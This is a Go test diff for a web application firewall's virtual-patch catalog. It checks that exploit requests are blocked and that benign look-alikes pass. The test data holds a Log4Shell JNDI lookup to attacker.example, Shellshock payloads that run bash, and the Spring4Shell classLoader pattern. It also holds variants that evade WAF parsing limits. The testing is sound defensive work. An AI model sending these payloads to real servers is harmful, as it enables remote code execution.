@@ -10,11 +10,14 @@ package app
 import (
 	"encoding/binary"
 	"net/http"
+	"net/url"
+	"strconv"
 	"strings"
 	"testing"
 	"time"
 
 	"github.com/footprintai/containarium/internal/caddytest"
+	"github.com/footprintai/containarium/internal/waf/vpatch"
 )
 
 const jsonLookup = `{"name":"${jndi:ldap://attacker.example/a}"}`
@@ -38,6 +41,94 @@ func wideBody(s string, width int, bigEndian, bom bool) string {
 		b = append(b, unit...)
 	}
 	return string(b)
+}
+
+// rawRequest is one request with a path and extra header lines, and a body
+// when contentType is set.
+func rawRequest(host, method, path string, headers []string, contentType, body string) []string {
+	head := method + " " + path + " HTTP/1.1\r\nHost: " + host + "\r\nAccept: */*\r\nConnection: close\r\n"
+	for _, h := range headers {
+		head += h + "\r\n"
+	}
+	if contentType != "" {
+		head += "Content-Type: " + contentType + "\r\nContent-Length: " + strconv.Itoa(len(body)) + "\r\n"
+	}
+	return []string{head + "\r\n" + body}
+}
+
+// Every catalog entry on one host (#4116): Caddy loads the one handler that
+// holds all their rules, each blocks its exploit, and ordinary requests that
+// look like them pass.
+func TestWAFRealCaddy_VirtualPatchCatalog(t *testing.T) {
+	const host = "catalog.waf.test"
+	c := caddytest.Start(t, "WAF_CADDY_BIN", host)
+	ip, port, hits := caddytest.Backend(t)
+
+	var patches []IngressPatch
+	for i, cve := range vpatch.CVEs() {
+		patches = append(patches, IngressPatch{ID: "p" + strconv.Itoa(i), CVE: cve, ExpiresAt: patchEpoch.Add(time.Hour)})
+	}
+	if len(patches) < 3 {
+		t.Fatalf("catalog has %d entries, want at least 3", len(patches))
+	}
+	src := &patchedWAF{staticWAF: staticWAF{def: RouteWAF{Tenant: "acme"}}, block: true,
+		patches: map[string][]IngressPatch{host: patches}}
+	p := NewProxyManager(c.AdminURL, "waf.test").OfferWAF()
+	p.SetIngressWAFSource(src)
+	now := patchEpoch
+	withClock(p, &now)
+	if err := NewRouteSyncJob(nil, p, 0).syncHTTPRoutes([]*RouteRecord{dbRoute(host, ip, port, RouteProtocolHTTP)}); err != nil {
+		t.Fatalf("sync: %v", err)
+	}
+	if o, ok := patchOutcomeFor(t, p, host); !ok || !o.Applied || len(o.IDs) != len(patches) {
+		t.Fatalf("patches not applied: %+v (reported %v)", o, ok)
+	}
+
+	const shellshock = "() { :;}; /bin/bash -c 'id'"
+	const springPattern = "class.module.classLoader.resources.context.parent.pipeline.first.pattern"
+	multipart := strings.ReplaceAll("--XX\nContent-Disposition: form-data; name=\""+springPattern+"\"\n\nx\n--XX--\n", "\n", "\r\n")
+	// What the engine parses before it stops: its default argument limit.
+	filler := strings.Repeat("a=1&", 1000)
+	for _, e := range []struct {
+		name  string
+		req   []string
+		block bool
+	}{
+		{"Log4Shell", caddytest.Log4Shell(t, host), true},
+		{"Shellshock in the user agent", rawRequest(host, "GET", "/cgi-bin/status", []string{"User-Agent: " + shellshock}, "", ""), true},
+		{"Shellshock in a cookie", rawRequest(host, "GET", "/cgi-bin/status", []string{"Cookie: session=" + shellshock}, "", ""), true},
+		{"Shellshock in a JSON value", rawRequest(host, "POST", "/cgi-bin/api", nil, "application/json", `{"x":"`+shellshock+`"}`), true},
+		{"Spring4Shell in the query", rawRequest(host, "GET", "/app?"+springPattern+"=x", nil, "", ""), true},
+		{"Spring4Shell in a form", rawRequest(host, "POST", "/app", nil, "application/x-www-form-urlencoded", "_"+springPattern+"=x"), true},
+		{"Spring4Shell in a multipart field", rawRequest(host, "POST", "/app", nil, "multipart/form-data; boundary=XX", multipart), true},
+		{"browser user agent", rawRequest(host, "GET", "/", []string{"User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko)"}, "", ""), false},
+		{"named shell function in a header", rawRequest(host, "GET", "/", []string{"X-Note: f() { :; }"}, "", ""), false},
+		{"JavaScript in a JSON body", rawRequest(host, "POST", "/api", nil, "application/json", `{"code":"const f = () => { return 1; }"}`), false},
+		{"parameters named class", rawRequest(host, "GET", "/app?class=premium&className=Foo&user.address.city=x", nil, "", ""), false},
+		{"exploit text as a value", rawRequest(host, "GET", "/search?q="+springPattern, nil, "", ""), false},
+		// #4131: past the engine's limit of 1000 parsed parameters, split on
+		// ";", a folded or encoded-line-break multipart name; and code and
+		// text the rules no longer refuse.
+		{"Spring4Shell in the query past the argument limit", rawRequest(host, "GET", "/app?"+filler+springPattern+"=x", nil, "", ""), true},
+		{"Spring4Shell in a form past the argument limit", rawRequest(host, "POST", "/app", nil, "application/x-www-form-urlencoded", filler+springPattern+"=x"), true},
+		{"Shellshock in the query past the argument limit", rawRequest(host, "GET", "/cgi-bin/status?"+filler+"x="+url.QueryEscape(shellshock), nil, "", ""), true},
+		{"Shellshock after a semicolon", rawRequest(host, "GET", "/cgi-bin/status?a=1;x="+url.QueryEscape(shellshock), nil, "", ""), true},
+		{"Spring4Shell on a folded multipart line", rawRequest(host, "POST", "/app", nil, "multipart/form-data; boundary=XX",
+			strings.Replace(multipart, "form-data; name=", "form-data;\r\n\tname=", 1)), true},
+		{"Spring4Shell after an encoded line break", rawRequest(host, "POST", "/app", nil, "multipart/form-data; boundary=XX",
+			strings.Replace(multipart, "form-data; name=", `form-data; filename="a%0d%0a.txt"; name=`, 1)), true},
+		{"many ordinary parameters", rawRequest(host, "GET", "/app?"+filler+"class=premium", nil, "", ""), false},
+		{"Dart and JavaScript code", rawRequest(host, "POST", "/scripts", nil, "text/plain",
+			"final f = () {\n  return 1;\n};\nexport default{watch:{\"form.name\"(){return 1}}};\n"), false},
+		{"text quoting a part header", rawRequest(host, "POST", "/notes", nil, "text/plain",
+			"Content-Disposition: form-data; name=\""+springPattern+"\""), false},
+	} {
+		if e.block {
+			c.Expect(t, hits, e.name, host, e.req, http.StatusForbidden, false)
+		} else {
+			c.Expect(t, hits, e.name, host, e.req, http.StatusOK, true)
+		}
+	}
 }
 
 func TestWAFRealCaddy_VirtualPatch(t *testing.T) {
